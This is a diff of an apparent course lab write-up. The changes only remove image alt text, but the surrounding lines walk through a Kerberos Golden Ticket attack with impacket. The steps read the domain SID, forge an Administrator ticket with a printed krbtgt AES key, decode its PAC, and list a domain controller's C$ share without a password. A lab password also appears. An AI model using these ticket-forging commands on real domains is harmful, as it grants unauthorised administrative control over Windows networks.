@@ -20,7 +20,7 @@ The forge needs the domain SID, which any low-privilege user can read:
 impacket-lookupsid 'ws08.local/student01:ChamplainWaze!@192.168.77.53' | grep -oE 'S-1-5-21-[0-9-]+' | head -1
 ```
 
-<img width="970" height="85" alt="lookupsid returning the domain SID S-1-5-21-308431957-3598334045-657958698" src="https://github.com/user-attachments/assets/0aab0e53-8c0d-4b0c-9b3c-b71474b99e14" />
+<img width="970" height="85" src="https://github.com/user-attachments/assets/0aab0e53-8c0d-4b0c-9b3c-b71474b99e14" />
 
 This returns `S-1-5-21-308431957-3598334045-657958698`.
 
@@ -35,7 +35,7 @@ faketime -f '+8h' impacket-ticketer \
     -domain ws08.local -user-id 500 -groups 512 Administrator
 ```
 
-<img width="790" height="354" alt="ticketer forging and signing the Administrator Golden Ticket to Administrator.ccache" src="https://github.com/user-attachments/assets/2b9b2b55-c951-4fbf-b839-e64fc9c70664" />
+<img width="790" height="354" src="https://github.com/user-attachments/assets/2b9b2b55-c951-4fbf-b839-e64fc9c70664" />
 
 This writes `/tmp/Administrator.ccache`. Each parameter is a claim written into the PAC: `-user-id 500` asserts the built-in Administrator, `-groups 512` asserts Domain Admins membership, and `-aesKey` is the `krbtgt` key that signs the whole thing and is the only reason the KDC will believe it.
 
@@ -48,7 +48,7 @@ impacket-describeTicket /tmp/Administrator.ccache \
     --aes e6c098c63b3bdda30bfc64da76890b37dd10608adc2fb556feb534b921ca2e30
 ```
 
-<img width="1078" height="1165" alt="describeTicket showing the decrypted PAC: Administrator, User RID 500, group 512 Domain Admins, 10-year lifetime" src="https://github.com/user-attachments/assets/80e9e4b7-079d-432d-8fda-f50ff8713436" />
+<img width="1078" height="1165" src="https://github.com/user-attachments/assets/80e9e4b7-079d-432d-8fda-f50ff8713436" />
 
 The decrypted PAC confirms every forged claim:
 
@@ -72,7 +72,7 @@ printf 'use c$\nls\nexit\n' | KRB5_CONFIG=/tmp/krb5.conf faketime -f '+8h' \
     impacket-smbclient -k -no-pass ws08-dc.ws08.local -target-ip 192.168.77.53 -dc-ip 192.168.77.53
 ```
 
-<img width="963" height="516" alt="smbclient listing the DC C$ share using only the forged ticket, no credentials" src="https://github.com/user-attachments/assets/8ea62ad9-57de-45d7-9213-b71474b99e14" />
+<img width="963" height="516" src="https://github.com/user-attachments/assets/8ea62ad9-57de-45d7-9213-b71474b99e14" />
 
 `-k` authenticates purely with the forged ticket in `KRB5CCNAME`, and `-no-pass` confirms no credential was supplied. The DC's `C$` is listed in full, so the forged ticket grants administrative access to the domain controller with no password in the chain.
 
